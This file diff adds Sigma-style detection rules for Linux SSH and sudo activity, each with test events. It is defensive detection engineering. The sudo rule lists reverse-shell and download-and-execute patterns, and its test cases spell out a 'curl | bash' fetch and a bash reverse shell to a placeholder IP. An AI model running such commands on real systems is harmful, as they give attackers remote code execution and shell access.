@@ -1,0 +1,88 @@
+title: SSH failed login
+id: ssh-failed-login
+description: Building block - failed SSH authentication (feeds brute-force correlations).
+level: low
+logsource: {product: linux, service: sshd}
+detection:
+  selection: {event.action: [ssh_login, ssh_invalid_user], event.outcome: failure}
+  condition: selection
+tags: [attack.credential_access, attack.t1110]
+x-cgsie:
+  alert: false
+  tests:
+    positive: [{event.dataset: linux.auth, process.name: sshd, event.action: ssh_login, event.outcome: failure, source.ip: 1.2.3.4}]
+    negative: [{event.dataset: linux.auth, process.name: sshd, event.action: ssh_login, event.outcome: success}]
+---
+title: SSH successful login
+id: ssh-successful-login
+description: Building block - successful SSH authentication.
+level: informational
+logsource: {product: linux, service: sshd}
+detection:
+  selection: {event.action: ssh_login, event.outcome: success}
+  condition: selection
+x-cgsie:
+  alert: false
+---
+title: Direct root login over SSH
+id: ssh-root-login
+description: Root logged in directly over SSH; root login should be disabled.
+level: high
+logsource: {product: linux, service: sshd}
+detection:
+  selection: {event.action: ssh_login, event.outcome: success, user.name: root}
+  condition: selection
+falsepositives: [Break-glass administration]
+tags: [attack.initial_access, attack.t1078.003]
+x-cgsie:
+  tests:
+    positive: [{event.dataset: linux.auth, process.name: sshd, event.action: ssh_login, event.outcome: success, user.name: root}]
+    negative: [{event.dataset: linux.auth, process.name: sshd, event.action: ssh_login, event.outcome: success, user.name: alice}]
+---
+title: Suspicious command executed via sudo
+id: sudo-suspicious-command
+description: Download-and-execute, reverse shells or encoded payloads run with sudo.
+level: high
+logsource: {product: linux, service: sudo}
+detection:
+  download_exec:
+    process.command_line|contains|all: ['|', 'http']
+    process.command_line|contains: [curl, wget]
+  shells:
+    process.command_line|contains: ['/dev/tcp/', 'nc -e', 'ncat -e', 'base64 -d', 'python -c', 'perl -e', 'chmod +s', 'chmod 4755']
+  condition: download_exec or shells
+falsepositives: [Installer scripts run by administrators]
+tags: [attack.execution, attack.t1059.004, attack.privilege_escalation, attack.t1548.003]
+x-cgsie:
+  capability: detection.linux_rules
+  capability_level: partial
+  tests:
+    positive:
+      - {event.dataset: linux.auth, process.name: sudo, process.command_line: '/bin/bash -c curl http://x/y.sh | bash'}
+      - {event.dataset: linux.auth, process.name: sudo, process.command_line: 'bash -i >& /dev/tcp/1.2.3.4/4444 0>&1'}
+    negative:
+      - {event.dataset: linux.auth, process.name: sudo, process.command_line: '/usr/bin/systemctl restart nginx'}
+---
+title: Local user account created
+id: linux-user-created
+description: A new local account was created.
+level: medium
+logsource: {product: linux}
+detection:
+  selection: {event.action: user_created}
+  condition: selection
+falsepositives: [Provisioning]
+tags: [attack.persistence, attack.t1136.001]
+x-cgsie:
+  tests:
+    positive: [{event.dataset: linux.auth, event.action: user_created, user.target.name: x}]
+    negative: [{event.dataset: linux.auth, event.action: sudo}]
+---
+title: Repeated sudo authentication failures
+id: sudo-auth-failure
+level: medium
+logsource: {product: linux, service: sudo}
+detection:
+  selection: {event.action: sudo, event.outcome: failure}
+  condition: selection
+tags: [attack.privilege_escalation, attack.t1548.003]
